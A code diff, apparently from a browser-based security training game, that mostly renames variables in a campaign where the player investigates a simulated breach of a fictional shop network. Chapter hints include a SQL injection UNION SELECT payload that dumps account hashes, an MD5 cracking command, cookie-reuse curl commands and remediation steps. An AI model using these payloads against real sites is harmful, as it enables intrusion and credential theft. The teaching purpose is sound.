+  function rewind(c3, i) {
+    if (!c3.marks?.[i]) return false;
+    Object.assign(c3, JSON.parse(JSON.stringify(c3.marks[i])));
+    c3.chapter = i;
+    for (const k of Object.keys(c3.marks)) if (+k > i) delete c3.marks[k];
     return true;
   }
-  var has = (c2, id) => c2.evidence.includes(id);
+  var has = (c3, id) => c3.evidence.includes(id);
 
   // src/campaign/network.js
   var YOUR_KEY = "KEY-learner";
@@ -8205,12 +8828,12 @@ Log in to fix it with: **ssh ops@shop.tayri.lab** (password **TayriOps-2026**).`
 ${id}
 -----END OPENSSH PRIVATE KEY-----
 `;
-  var f = (c2, owner = "root", mode = 420) => ({ c: c2, owner, group: owner, mode });
-  function buildNetwork(w, c2, { seat = "learner", ops = false, scars = false } = {}) {
-    const X = c2.facts, night = c2.night;
+  var f = (c3, owner = "root", mode = 420) => ({ c: c3, owner, group: owner, mode });
+  function buildNetwork(w, c3, { seat = "learner", ops = false, scars = false } = {}) {
+    const X = c3.facts, night = c3.night;
     const me = seat === "learner" ? attacker(w) : soc(w);
     const opsAccess = ops ? { ops: { ...opsUser.ops, keys: [SOC_KEY, YOUR_KEY] } } : { ...opsUser };
-    const implant = c2.choices.implant !== "pull" && !(scars && night?.closed?.implant);
+    const implant = c3.choices.implant !== "pull" && !(scars && night?.closed?.implant);
     const web3 = shopHost(w, {
       name: "web01",
       ips: ["10.10.10.20", "10.10.20.20"],
@@ -8248,7 +8871,7 @@ rm /tmp/.o.tgz
         } : {}
       }
     });
-    const keyOpen = c2.choices.mira !== "lock" && !(scars && night?.closed?.key);
+    const keyOpen = c3.choices.mira !== "lock" && !(scars && night?.closed?.key);
     const files = w.addHost({
       name: "files01",
       ips: ["10.10.10.30", "10.10.20.30"],
@@ -8260,7 +8883,7 @@ rm /tmp/.o.tgz
       files: {
         "/home/mira/rota.txt": f(`On call, file server
 
-${dayOf(c2, 6)} to ${dayOf(c2, 4)}   MIRA AWAY. No laptop, no phone. Nora covers.
+${dayOf(c3, 6)} to ${dayOf(c3, 4)}   MIRA AWAY. No laptop, no phone. Nora covers.
 Other nights             Mira, from home, daytime only.
 `, "mira"),
         "/home/mira/inbox.txt": f("From: Jonas\nDid you set up a sync from web01 to your box? I see jobs in the log.\n\nFrom: Mira\nNo. I thought that was yours.\n", "mira"),
@@ -8310,7 +8933,7 @@ E.C.
     old.fs.get("/home/ecrane/.hush").owner = "ecrane";
     old.fs.get("/home/ecrane/.hush").mode = 448;
     delete w.dns.old01;
-    history(w, c2, { web: web3, files, old });
+    history(w, c3, { web: web3, files, old });
     if (scars && night) {
       if (night.closed.deploy === "password-off") {
         web3.fs.put("/etc/ssh/sshd_config", web3.fs.read("/etc/ssh/sshd_config").replace("PasswordAuthentication yes", "PasswordAuthentication no"));
@@ -8330,37 +8953,37 @@ E.C.
         w.log(web3, "auth", "useradd[4410]: new user: name=support, uid=0", { ip: INTRUDER, user: "support", type: "useradd", sev: "high" });
       }
     }
-    unpackHome(c2, me, seat === "learner" ? "learner" : "analyst");
+    unpackHome(c3, me, seat === "learner" ? "learner" : "analyst");
     return { me, web: web3, files, db: db2, old, live() {
       detectors(w);
       customers(w);
     } };
   }
-  function history(w, c2, { web: web3, files, old }) {
-    const ssh = (h2, user, ip, t, how) => w.log(h2, "auth", `sshd[${2e3 + t % 7e3}]: Accepted ${how} for ${user} from ${ip} port ${3e4 + t % 2e4} ssh2`, { ip, user, type: "ssh_ok", sev: "info", t });
+  function history(w, c3, { web: web3, files, old }) {
+    const ssh = (h2, user, ip, t2, how) => w.log(h2, "auth", `sshd[${2e3 + t2 % 7e3}]: Accepted ${how} for ${user} from ${ip} port ${3e4 + t2 % 2e4} ssh2`, { ip, user, type: "ssh_ok", sev: "info", t: t2 });
     const rows2 = [];
-    const at = (t, fn) => rows2.push([t, fn]);
-    const first = nightAt(c2, 1) - 26 * 36e5;
-    at(first, (t) => w.log(files, "sys", `vpn: session opened for ecrane from ${INTRUDER}, routed to ${OLD}`, { ip: INTRUDER, user: "ecrane", type: "vpn", sev: "info", t }));
-    for (let k = 0; k < 9; k++) at(first + 9e5 + k * 4e3, (t) => w.log(web3, "auth", `sshd[1811]: Failed password for deploy from ${INTRUDER} port 40112 ssh2`, { ip: INTRUDER, user: "deploy", type: "ssh_fail", sev: "low", t }));
+    const at = (t2, fn) => rows2.push([t2, fn]);
+    const first = nightAt(c3, 1) - 26 * 36e5;
+    at(first, (t2) => w.log(files, "sys", `vpn: session opened for ecrane from ${INTRUDER}, routed to ${OLD}`, { ip: INTRUDER, user: "ecrane", type: "vpn", sev: "info", t: t2 }));
+    for (let k = 0; k < 9; k++) at(first + 9e5 + k * 4e3, (t2) => w.log(web3, "auth", `sshd[1811]: Failed password for deploy from ${INTRUDER} port 40112 ssh2`, { ip: INTRUDER, user: "deploy", type: "ssh_fail", sev: "low", t: t2 }));
     for (let n = 1; n <= 8; n++) {
-      at(nightAt(c2, n), (t) => ssh(web3, "deploy", INTRUDER, t, "password"));
-      at(nightAt(c2, n, 140), (t) => ssh(files, "mira", OLD, t, "publickey"));
-      const day = nightAt(c2, n) + 7.4 * 36e5;
-      at(day, (t) => ssh(web3, "deploy", "10.10.20.42", t, "password"));
-      if (n < 3 || n > 5) at(day + 15e5, (t) => ssh(files, "mira", "10.10.20.41", t, "publickey"));
-      if (c2.choices.implant === "watch") at(nightAt(c2, n, 65), (t) => w.log(web3, "proc", `audit: EXECVE uid=0 a0="${SCRIPT}" reports to ${OLD}:22`, { user: "root", type: "beacon", sev: "med", t, ip: OLD }));
+      at(nightAt(c3, n), (t2) => ssh(web3, "deploy", INTRUDER, t2, "password"));
+      at(nightAt(c3, n, 140), (t2) => ssh(files, "mira", OLD, t2, "publickey"));
+      const day = nightAt(c3, n) + 7.4 * 36e5;
+      at(day, (t2) => ssh(web3, "deploy", "10.10.20.42", t2, "password"));
+      if (n < 3 || n > 5) at(day + 15e5, (t2) => ssh(files, "mira", "10.10.20.41", t2, "publickey"));
+      if (c3.choices.implant === "watch") at(nightAt(c3, n, 65), (t2) => w.log(web3, "proc", `audit: EXECVE uid=0 a0="${SCRIPT}" reports to ${OLD}:22`, { user: "root", type: "beacon", sev: "med", t: t2, ip: OLD }));
     }
-    rows2.filter(([t]) => t < c2.start).sort((a, b) => a[0] - b[0]).forEach(([t, fn]) => fn(t));
+    rows2.filter(([t2]) => t2 < c3.start).sort((a, b) => a[0] - b[0]).forEach(([t2, fn]) => fn(t2));
     void old;
   }
 
   // src/campaign/night.js
-  function deployShut(web3, c2) {
+  function deployShut(web3, c3) {
     const u = web3.users.deploy;
     if (!u || u.locked || u.nologin) return "locked";
     if (web3.sshConf?.passwordauthentication === "no") return "password-off";
-    if (u.pass !== c2.facts.deployPw) return "changed";
+    if (u.pass !== c3.facts.deployPw) return "changed";
     if (!sudoRules(web3, u).some((r) => r.cmds.some((q) => q === "ALL" || q.endsWith("/find")))) return "sudo";
     if (!web3.svc.ssh.active || !web3.fwAllows("203.0.113.201", 22) || web3.isolated) return "firewall";
     return null;
@@ -8370,12 +8993,12 @@ E.C.
   var shopUp = (web3) => web3.svc.nginx.active && !web3.isolated && web3.fwAllows("198.51.100.14", 80);
   var PREP = { beginner: 300, standard: 210, expert: 120 };
   var NinthNight = class {
-    constructor(w, net, c2, { level = "standard", say = () => {
+    constructor(w, net, c3, { level = "standard", say = () => {
     }, onTick = () => {
     }, onEnd = () => {
     } } = {}) {
-      Object.assign(this, { w, web: net.web, files: net.files, c: c2, say, onTick, onEnd });
-      this.wary = c2.choices.implant === "pull";
+      Object.assign(this, { w, web: net.web, files: net.files, c: c3, say, onTick, onEnd });
+      this.wary = c3.choices.implant === "pull";
       this.left = Math.round(PREP[level] * (this.wary ? 0.75 : 1));
       this.ip = INTRUDER;
       this.hops = this.wary ? 3 : 2;
@@ -8385,7 +9008,7 @@ E.C.
       this.ways = {
         deploy: { at: 0, shut: 0, done: false },
         implant: { at: 0, shut: 0, done: this.wary },
-        key: { at: 0, shut: 0, done: c2.choices.mira === "lock" }
+        key: { at: 0, shut: 0, done: c3.choices.mira === "lock" }
       };
     }
     start() {
@@ -8428,7 +9051,7 @@ E.C.
       }
     }
     tick() {
-      const { w, web: web3, files, c: c2 } = this, { deploy, implant, key } = this.ways;
+      const { w, web: web3, files, c: c3 } = this, { deploy, implant, key } = this.ways;
       this.watchShop(6);
       if (!deploy.done) {
         if (deploy.pid && !web3.procs.some((p) => p.pid === deploy.pid)) {
@@ -8436,9 +9059,9 @@ E.C.
           deploy.at = 0;
           this.say("You cut their session on web01. They are dialing back in.");
         }
-        const shut = deployShut(web3, c2);
+        const shut = deployShut(web3, c3);
         if (shut && shut !== "sudo") {
-          if (shut !== "firewall" && web3.fwAllows(this.ip, 22)) web3.sshAuth("deploy", { pass: c2.facts.deployPw + (shut === "locked" ? "" : "!") }, this.ip);
+          if (shut !== "firewall" && web3.fwAllows(this.ip, 22)) web3.sshAuth("deploy", { pass: c3.facts.deployPw + (shut === "locked" ? "" : "!") }, this.ip);
           deploy.at = 0;
           this.blocked(deploy, "Jonas's account no longer opens web01 for them.");
         } else if (!web3.fwAllows(this.ip, 22)) {
@@ -8447,7 +9070,7 @@ E.C.
             this.say(`You blocked their address. They came back as ${this.ip}. An address is cheap. Take away the way in.`);
           } else this.blocked(deploy, "They are out of addresses.");
         } else if (deploy.at === 0) {
-          const a = web3.sshAuth("deploy", { pass: c2.facts.deployPw }, this.ip);
+          const a = web3.sshAuth("deploy", { pass: c3.facts.deployPw }, this.ip);
           if (a.ok) {
             deploy.pid = a.pid;
             deploy.at = 1;
@@ -8541,23 +9164,23 @@ E.C.
   ];
   var CULPRIT = "elias";
   var PROOF = ["vpn", "ticket", "reuse", "draft"];
-  function verdict(c2, who, picks) {
-    const strong2 = picks.filter((x) => PROOF.includes(x)).length, n = c2.night || { lost: [] };
+  function verdict(c3, who, picks) {
+    const strong2 = picks.filter((x) => PROOF.includes(x)).length, n = c3.night || { lost: [] };
     if (who !== CULPRIT) return { ending: "wrong", strong: strong2 };
-    return { ending: strong2 >= 2 && !n.lost.length && !n.shopDown && !c2.wrong ? "clean" : "scarred", strong: strong2 };
+    return { ending: strong2 >= 2 && !n.lost.length && !n.shopDown && !c3.wrong ? "clean" : "scarred", strong: strong2 };
   }
   var keep = (net, path, text, mode = 420) => {
     const u = net.me.kind === "you" && net.me.users.learner ? "learner" : "analyst", p = net.me.users[u].home + "/" + path;
     if (!net.me.fs.get(p)) net.me.fs.put(p, text, { owner: u, group: u, mode });
   };
-  var staff = (c2) => `TAYRI GEAR, people with a shop account
+  var staff = (c3) => `TAYRI GEAR, people with a shop account
 
 admin    shared, kept by Mira
 nora     Nora, customer care
 jonas    Jonas, developer
 
 Mira runs the file server and has no shop account.
-Elias Crane (systems) left on ${dayOf(c2, 42)}. Access removed.
+Elias Crane (systems) left on ${dayOf(c3, 42)}. Access removed.
 `;
   var scope = `SCOPE OF WORK
 
@@ -8572,7 +9195,7 @@ Machines we know about
 If you find one of ours that is not on this list, it is in scope too.
 `;
   var CHAPTERS = [
-    (c2) => ({
+    (c3) => ({
       id: "camp-1",
       title: "The list",
       level: 2,
@@ -8584,7 +9207,7 @@ If you find one of ours that is not on this list, it is in scope too.
       goal: "Read `~/case/scope.txt`. Map `10.10.10.0/24`, find the machine that is not on their list, and find what the shop left lying in the open. Save the address of the extra machine in `~/case/unknown.txt`.",
       must: [4],
       build(w) {
-        const net = buildNetwork(w, c2);
+        const net = buildNetwork(w, c3);
         keep(net, "case/scope.txt", scope);
         net.live();
         return { entry: { host: "tayri", user: "learner" }, net };
@@ -8602,7 +9225,7 @@ If you find one of ours that is not on this list, it is in scope too.
       ],
       outro: ["A machine they forgot, and a password they are embarrassed about.", "Keep both. We are not the first to find them."]
     }),
-    (c2) => ({
+    (c3) => ({
       id: "camp-2",
       title: "One name too many",
       level: 3,
@@ -8614,8 +9237,8 @@ If you find one of ours that is not on this list, it is in scope too.
       goal: "Get the account list out of `shop.tayri.lab` and compare it with `~/case/staff.txt`. One account belongs to nobody. Get into the shop with it and read what its owner left in the admin area.",
       must: [4],
       build(w) {
-        const net = buildNetwork(w, c2);
-        keep(net, "case/staff.txt", staff(c2));
+        const net = buildNetwork(w, c3);
+        keep(net, "case/staff.txt", staff(c3));
         net.live();
         return { entry: { host: "tayri", user: "learner" }, net };
       },
@@ -8623,7 +9246,7 @@ If you find one of ours that is not on this list, it is in scope too.
         { do: "Make the products page break by adding a single quote to the category.", hint: `curl -s "http://shop.tayri.lab/products?category=bags'"`, check: (p) => p.out(/SQL error/, /curl/) },
         { do: "Use UNION SELECT to print the name, password hash and role of every account.", hint: `curl -s "http://shop.tayri.lab/products?category=x' UNION SELECT name,password,role FROM users -- -"`, check: (p) => p.out(/support[\s\S]*[a-f0-9]{32}/, /union/i), say: "Now count them." },
         { do: "Compare the names with ~/case/staff.txt.", hint: "cat ~/case/staff.txt", check: (p) => p.out(/people with a shop account/), say: "support. An admin that nobody hired. Someone was here before you, and made themselves at home." },
-        { do: "Crack the password hash of the account that belongs to nobody.", hint: 'echo "support:THEHASH" > ~/case/support.hash, then: john --format=raw-md5 --wordlist=/usr/share/wordlists/common.txt ~/case/support.hash', check: (p) => p.out(new RegExp(c2.facts.supportPw), /john|hashcat/), say: "Remember that password. People who break in are people. They reuse them too." },
+        { do: "Crack the password hash of the account that belongs to nobody.", hint: 'echo "support:THEHASH" > ~/case/support.hash, then: john --format=raw-md5 --wordlist=/usr/share/wordlists/common.txt ~/case/support.hash', check: (p) => p.out(new RegExp(c3.facts.supportPw), /john|hashcat/), say: "Remember that password. People who break in are people. They reuse them too." },
         { do: "Log in to the shop as support and open the admin page.", hint: 'curl -s -i -d "user=support&pass=THEPASSWORD" http://shop.tayri.lab/login shows a session cookie. Then: curl -s -b "session=THECOOKIE" http://shop.tayri.lab/admin', check: (p) => p.out(/web01 does the pulling now/) }
       ],
       finds: [
@@ -8632,7 +9255,7 @@ If you find one of ours that is not on this list, it is in scope too.
       ],
       outro: ["02:17, every night. That is not a visitor. That is a routine.", "The note says web01 does the work. We need to be inside web01."]
     }),
-    (c2) => ({
+    (c3) => ({
       id: "camp-3",
       title: "Eight nights",
       level: 4,
@@ -8644,7 +9267,7 @@ If you find one of ours that is not on this list, it is in scope too.
       goal: "Get into **web01** as **deploy**. Find out who else uses that account, become root, and find what runs at 02:17 and which key it uses to send the orders on.",
       must: [1, 5],
       build(w) {
-        const net = buildNetwork(w, c2);
+        const net = buildNetwork(w, c3);
         net.live();
         return { entry: { host: "tayri", user: "learner" }, net };
       },
@@ -8676,7 +9299,7 @@ ${MIRA_KEY}
 `, m: 420 };
       }
     }),
-    (c2) => ({
+    (c3) => ({
       id: "camp-4",
       title: "Mira's door",
       level: 3,
@@ -8688,7 +9311,7 @@ ${MIRA_KEY}
       goal: "Use `~/case/id_sync` to get into **files01** as **mira**. Find where the stolen orders are kept and where the nightly logins come from. Copy `orders-n8.enc` into `~/case/`.",
       must: [3, 4],
       build(w) {
-        const net = buildNetwork(w, c2);
+        const net = buildNetwork(w, c3);
         net.live();
         return { entry: { host: "tayri", user: "learner" }, net };
       },
@@ -8710,7 +9333,7 @@ ${MIRA_KEY}
         if (cc.home["case/id_sync"]) cc.home["case/id_sync"].m = 384;
       }
     }),
-    (c2) => ({
+    (c3) => ({
       id: "camp-5",
       title: "The other side of the glass",
       level: 3,
@@ -8723,11 +9346,11 @@ ${MIRA_KEY}
       goal: "Use the log search to follow `203.0.113.66` and `10.10.10.77` back to the day before the first night. Find whose account opened the door, then find out in `~/tickets` why that account still worked.",
       must: [2, 3],
       build(w) {
-        const net = buildNetwork(w, c2, { seat: "analyst" });
-        const t = c2.facts.ticket, put = (n, s2) => net.me.fs.put(`/home/analyst/tickets/${n}`, s2, { owner: "analyst", group: "analyst" });
+        const net = buildNetwork(w, c3, { seat: "analyst" });
+        const t2 = c3.facts.ticket, put = (n, s2) => net.me.fs.put(`/home/analyst/tickets/${n}`, s2, { owner: "analyst", group: "analyst" });
         net.me.fs.mkdirp("/home/analyst/tickets", { owner: "analyst", group: "analyst" });
-        put(`${t}-offboarding.txt`, `TICKET ${t}
-Opened by   Nora, ${dayOf(c2, 42)}
+        put(`${t2}-offboarding.txt`, `TICKET ${t2}
+Opened by   Nora, ${dayOf(c3, 42)}
 
 Elias Crane has left. Please:
   1. disable the account ecrane everywhere, VPN included
@@ -8736,7 +9359,7 @@ Elias Crane has left. Please:
 Status      closed, "all done"
 Closed by   ecrane
 `);
-        put(`${t + 12}-printer.txt`, `TICKET ${t + 12}
+        put(`${t2 + 12}-printer.txt`, `TICKET ${t2 + 12}
 Opened by   Nora
 
 The printer is on fire again. Not a figure of speech.
@@ -8744,7 +9367,7 @@ The printer is on fire again. Not a figure of speech.
 Status      closed
 Closed by   mira
 `);
-        put(`${t + 19}-slow-shop.txt`, `TICKET ${t + 19}
+        put(`${t2 + 19}-slow-shop.txt`, `TICKET ${t2 + 19}
 Opened by   Jonas
 
 Shop is slow for a few minutes around 02:15 at night. Probably backups.
@@ -8771,8 +9394,8 @@ Closed by   jonas
       finds: [
         { id: "vpn", check: (p) => p.marks.vpn },
         { id: "ticket", check: (p) => p.out(/Closed by\s+ecrane/) },
-        ...c2.choices.implant === "watch" ? [{ id: "beacon", check: (p) => p.marks.beacon }] : [],
-        ...has(c2, "relay") ? [] : [{ id: "relay", check: (p) => p.marks.mira }]
+        ...c3.choices.implant === "watch" ? [{ id: "beacon", check: (p) => p.marks.beacon }] : [],
+        ...has(c3, "relay") ? [] : [{ id: "relay", check: (p) => p.marks.mira }]
       ],
       outro: ["A login is not a person. Not yet. You learned that from Mira.", "And Mira is the problem now. The stolen key opens her account, and she is asleep."],
       choice: {
@@ -8787,10 +9410,10 @@ Closed by   jonas
         if (cc.choices.mira === "call" && !has(cc, "statement")) cc.evidence.push("statement");
       }
     }),
-    (c2) => {
-      const watch = c2.choices.implant !== "pull", key = c2.choices.mira !== "lock";
+    (c3) => {
+      const watch = c3.choices.implant !== "pull", key = c3.choices.mira !== "lock";
       const steps2 = [
-        { do: "Shut Jonas's account as a way into web01. Blocking one address will not be enough.", hint: "ssh ops@web01, then: sudo usermod -L deploy", check: (p) => !!deployShut(p.w.hosts.web01, c2), say: "Good. That one stays shut, whatever address they use." },
+        { do: "Shut Jonas's account as a way into web01. Blocking one address will not be enough.", hint: "ssh ops@web01, then: sudo usermod -L deploy", check: (p) => !!deployShut(p.w.hosts.web01, c3), say: "Good. That one stays shut, whatever address they use." },
         watch && { do: "Remove the script you left running on web01.", hint: `ssh ops@web01, then: sudo rm ${IMPLANT}`, check: (p) => implantGone(p.w.hosts.web01), say: "It told us what it knew. Good riddance." },
         key && { do: "Stop the stolen key from opening Mira's account on files01.", hint: `ssh ops@files01, then: sudo sed -i '/KEY-mira-sync/d' /home/mira/.ssh/authorized_keys`, check: (p) => keyShut(p.w.hosts.files01), say: "files01 no longer knows that key." },
         { do: "Keep the shop open and hold until they give up.", hint: "Watch the alerts. If they get in, find the session with: ps aux, then: sudo kill PID", check: (p) => !!p.w.data.night?.over }
@@ -8812,7 +9435,7 @@ Close each way in before they use it. The shop on web01 has to stay open for cus
         must: [steps2.length - 1],
         steps: steps2,
         build(w) {
-          const net = buildNetwork(w, c2, { seat: "analyst" });
+          const net = buildNetwork(w, c3, { seat: "analyst" });
           net.live();
           return { entry: { host: "soc", user: "analyst" }, net };
         },
@@ -8820,7 +9443,7 @@ Close each way in before they use it. The shop on web01 has to stay open for cus
         outro: (cc) => cc.night.lost.length ? ["They got through. Look at it, and remember what it looked like.", cc.night.lost.includes("files") ? "Eight nights of orders are gone. We cannot take that back." : "The ninth night is gone. We cannot take that back.", "We can still take the name."] : cc.night.shopDown ? ["Nothing left the building. Nothing got in either, for a while. The shop was dark too long.", "They hung up. And when they did, they went quiet on .77 as well."] : ["Nothing left the building.", "They hung up. And when they did, they went quiet on .77 as well.", "So let us go and see who lives there."]
       };
     },
-    (c2) => ({
+    (c3) => ({
       id: "camp-7",
       title: "The machine nobody switched off",
       level: 4,
@@ -8834,8 +9457,8 @@ You know whose machine this was, and you have already cracked one of the intrude
       goal: `Get into **old01** (\`${OLD}\`), which only listens to files01. Your account on files01 is **ops**. Find out who uses it, then open \`~/case/orders-n8.enc\` on your own machine. The note on files01 said how it is locked.`,
       must: [2, 4],
       build(w) {
-        const net = buildNetwork(w, c2, { ops: true, scars: true });
-        keep(net, "case/orders-n8.enc", c2.facts.archives[8]);
+        const net = buildNetwork(w, c3, { ops: true, scars: true });
+        keep(net, "case/orders-n8.enc", c3.facts.archives[8]);
         net.live();
         return { entry: { host: "tayri", user: "learner" }, net };
       },
@@ -8852,17 +9475,17 @@ You know whose machine this was, and you have already cracked one of the intrude
       ],
       outro: ["Real names. Real cards. That is what was in the box.", "You have everything you need. Do not hand it over with the doors still open."]
     }),
-    (c2) => {
-      const n = c2.night || { lost: [], closed: {} }, d = n.closed;
+    (c3) => {
+      const n = c3.night || { lost: [], closed: {} }, d = n.closed;
       const steps2 = [
         (!d.deploy || d.deploy === "firewall") && { do: "web01: the deploy password is still known to the intruder. Lock the account.", hint: "ssh ops@web01, then: sudo usermod -L deploy", check: (p) => {
-          const k = deployShut(p.w.hosts.web01, c2);
+          const k = deployShut(p.w.hosts.web01, c3);
           return !!k && k !== "firewall" && k !== "sudo";
         } },
         d.deploy !== "sudo" && { do: "web01: deploy may still run find as root. Take that line out of /etc/sudoers.", hint: `ssh ops@web01, then: sudo sed -i '/usr.bin.find/d' /etc/sudoers`, check: (p) => !/^deploy .*find/m.test(p.w.hosts.web01.fs.read("/etc/sudoers")) },
         n.lost.includes("web") && { do: "web01: the intruder left an account with root power. Delete it.", hint: "cat /etc/passwd shows support with user number 0. Then: sudo userdel support", check: (p) => !p.w.hosts.web01.users.support },
-        c2.choices.implant !== "pull" && !d.implant && { do: "web01: the script that runs at 02:17 is still there. Remove it.", hint: `sudo rm ${IMPLANT}`, check: (p) => implantGone(p.w.hosts.web01) },
-        c2.choices.mira !== "lock" && !d.key && { do: "files01: the stolen key still opens Mira's account. Remove it.", hint: `ssh ops@files01, then: sudo sed -i '/KEY-mira-sync/d' /home/mira/.ssh/authorized_keys`, check: (p) => keyShut(p.w.hosts.files01) },
+        c3.choices.implant !== "pull" && !d.implant && { do: "web01: the script that runs at 02:17 is still there. Remove it.", hint: `sudo rm ${IMPLANT}`, check: (p) => implantGone(p.w.hosts.web01) },
+        c3.choices.mira !== "lock" && !d.key && { do: "files01: the stolen key still opens Mira's account. Remove it.", hint: `ssh ops@files01, then: sudo sed -i '/KEY-mira-sync/d' /home/mira/.ssh/authorized_keys`, check: (p) => keyShut(p.w.hosts.files01) },
         { do: "files01: delete the stolen archives from the hidden folder. Your copy is the evidence.", hint: `ssh ops@files01, then: sudo rm -r ${STAGE}`, check: (p) => !p.w.hosts.files01.fs.walk(STAGE).some((x) => x.endsWith(".enc")) },
         { do: "old01: cut the forgotten machine off the network from your console.", hint: "exit back to your console, then: sudo isolate old01", check: (p) => !!p.w.hosts.old01.isolated, say: "Six weeks late." }
       ].filter(Boolean);
@@ -8881,7 +9504,7 @@ You know whose machine this was, and you have already cracked one of the intrude
         must: steps2.map((_, i) => i),
         steps: steps2,
         build(w) {
-          const net = buildNetwork(w, c2, { seat: "analyst", ops: true, scars: true });
+          const net = buildNetwork(w, c3, { seat: "analyst", ops: true, scars: true });
           net.live();
           return { entry: { host: "soc", user: "analyst" }, net };
         },
@@ -8894,14 +9517,14 @@ You know whose machine this was, and you have already cracked one of the intrude
     clean: { title: "Nothing left the building", lines: ["Elias Crane. Yes.", "Your proof stands on its own. They will pick him up before lunch.", "The orders are safe, the shop never closed, and a machine that should have been switched off six weeks ago is finally dark.", "He warned them three times and nobody wrote it down. Put that in the report too.", "You did this properly. I will not need to watch this network tonight."] },
     scarred: { title: "The right name, and a bill" }
   };
-  function endingLines(c2, v) {
+  function endingLines(c3, v) {
     if (v.ending === "clean") return ENDINGS.clean.lines;
     if (v.ending === "scarred") {
-      const L = ["Elias Crane. Yes."], n = c2.night || { lost: [] };
+      const L = ["Elias Crane. Yes."], n = c3.night || { lost: [] };
       if (v.strong < 2) L.push("But your proof is thin. A good lawyer walks him out by the evening. The name was right. The case was not.");
       if (n.lost.includes("files")) L.push("Eight nights of orders reached the buyer. Tayri Gear is calling every customer today, one by one.");
       else if (n.lost.includes("web")) L.push("The last night of orders reached the buyer. Tayri Gear is calling those customers today.");
-      if (c2.wrong) L.push("You gave me an innocent name first. The client heard it. That person will not forget it either.");
+      if (c3.wrong) L.push("You gave me an innocent name first. The client heard it. That person will not forget it either.");
       if (n.shopDown) L.push("And the shop was dark in the busiest week of the year. They will remember that part.");
       L.push("He warned them three times and nobody wrote it down. Put that in the report too.", "It is over. It could have cost less. You know where.");
       return L;
@@ -8960,9 +9583,9 @@ You know whose machine this was, and you have already cracked one of the intrude
       if (this.busy || this.api.wm.gate) return;
       this.busy = true;
       try {
-        const c2 = this.c;
+        const c3 = this.c;
         if (i >= CHAPTERS.length) return await this.name();
-        mark(c2, i);
+        mark(c3, i);
         this.save();
         const ch = this.chapter(i);
         await scene({ kicker: `Chapter ${NUM[i].toLowerCase()}`, title: ch.title, lines: ch.intro, next: ch.live ? "Start the clock" : "Begin" });
@@ -8973,7 +9596,7 @@ You know whose machine this was, and you have already cracked one of the intrude
     }
     /* radio lines, evidence and the ninth night, all driven by the running lab */
     wire(ch, s2, r) {
-      const c2 = this.c, { wm: wm2 } = this.api, radio = new Radio(wm2.desk, (t) => s2.onSay?.(t)), said = /* @__PURE__ */ new Set(), found = new Set(c2.evidence);
+      const c3 = this.c, { wm: wm2 } = this.api, radio = new Radio(wm2.desk, (t2) => s2.onSay?.(t2)), said = /* @__PURE__ */ new Set(), found = new Set(c3.evidence);
       this.run = { s: s2, r, radio, found };
       const look = () => {
         if (s2._won && !ch.live) return;
@@ -9007,14 +9630,14 @@ You know whose machine this was, and you have already cracked one of the intrude
         s2.w.paused = !s2.w.paused;
         pause.textContent = s2.w.paused ? "Resume" : "Pause";
       } }, "Pause");
-      const night = new NinthNight(s2.w, r.net, c2, {
+      const night = new NinthNight(s2.w, r.net, c3, {
         level: s2.level,
-        say: (t, kind) => radio.say(t, kind),
+        say: (t2, kind) => radio.say(t2, kind),
         onTick: (left) => {
           time.textContent = left > 0 ? `02:17 in ${Math.floor(left / 60)}:${String(left % 60).padStart(2, "0")}` : "THEY ARE HERE";
         },
         onEnd: (res) => {
-          c2.night = res;
+          c3.night = res;
           wm2.setTray([]);
           setTimeout(() => {
             if (!s2.w.dead) s2.win();
@@ -9027,38 +9650,38 @@ You know whose machine this was, and you have already cracked one of the intrude
       night.start();
     }
     async finish(i, ch, level) {
-      const c2 = this.c, { s: s2, r, radio, found } = this.run, { wm: wm2, clearAll: clearAll2 } = this.api;
+      const c3 = this.c, { s: s2, r, radio, found } = this.run, { wm: wm2, clearAll: clearAll2 } = this.api;
       if (this.busy) return;
       this.busy = true;
       try {
         await radio.drain();
         if (s2.w.dead) return;
         const say = (o) => scene({ kicker: `Chapter ${NUM[i].toLowerCase()}`, title: ch.title, ...o });
-        await say({ lines: typeof ch.outro === "function" ? ch.outro(c2) : ch.outro, next: "Continue" });
-        if (ch.live && c2.night.lost.length) {
+        await say({ lines: typeof ch.outro === "function" ? ch.outro(c3) : ch.outro, next: "Continue" });
+        if (ch.live && c3.night.lost.length) {
           const pick2 = await ask({ kicker: "The ninth night", title: "They got something. Do you live with it?", options: [
             { id: "on", label: "Carry on", text: "The loss stays in the story, and in the ending." },
             { id: "again", label: "Play the night again", text: "Back to the operations room, with the clock reset." }
           ] });
           if (pick2 === "again") {
             clearAll2();
-            rewind(c2, i);
+            rewind(c3, i);
             this.save();
             this.busy = false;
             return this.play(i);
           }
         }
-        c2.evidence = [...found];
+        c3.evidence = [...found];
         if (ch.choice) {
           const id = await ask({ kicker: "Your call", title: ch.choice.ask, options: ch.choice.options });
-          c2.choices[ch.choice.id] = id;
+          c3.choices[ch.choice.id] = id;
           await scene({ lines: [ch.choice.options.find((o) => o.id === id).reply], next: "Continue" });
         }
-        if (!ch.live) packHome(c2, r.net.me, r.net.me.users[r.entry.user].home);
-        ch.after?.(c2);
-        c2.done.push(i);
-        c2.levels[i] = level;
-        c2.chapter = i + 1;
+        if (!ch.live) packHome(c3, r.net.me, r.net.me.users[r.entry.user].home);
+        ch.after?.(c3);
+        c3.done.push(i);
+        c3.levels[i] = level;
+        c3.chapter = i + 1;
         this.save();
         clearAll2();
         if (ch.final) return await this.name();
@@ -9069,18 +9692,18 @@ You know whose machine this was, and you have already cracked one of the intrude
       }
     }
     async name() {
-      const c2 = this.c;
+      const c3 = this.c;
       for (; ; ) {
-        const { who, picks } = await accuse({ suspects: SUSPECTS, evidence: c2.evidence.map((id) => ({ id, ...EVIDENCE[id] })) }), v = verdict(c2, who, picks);
+        const { who, picks } = await accuse({ suspects: SUSPECTS, evidence: c3.evidence.map((id) => ({ id, ...EVIDENCE[id] })) }), v = verdict(c3, who, picks);
         if (v.ending === "wrong") {
-          c2.wrong = (c2.wrong || 0) + 1;
+          c3.wrong = (c3.wrong || 0) + 1;
           this.save();
           await scene({ title: "No.", lines: wrongLines[who], next: "Look again" });
           continue;
         }
-        c2.ending = v.ending;
+        c3.ending = v.ending;
         this.save();
-        await scene({ kicker: TITLE, title: ENDINGS[v.ending].title, lines: endingLines(c2, v), next: "Close the case" });
+        await scene({ kicker: TITLE, title: ENDINGS[v.ending].title, lines: endingLines(c3, v), next: "Close the case" });
         window.dispatchEvent(new CustomEvent("bp-campaign-end", { detail: { ending: v.ending } }));
         return this.open();
       }
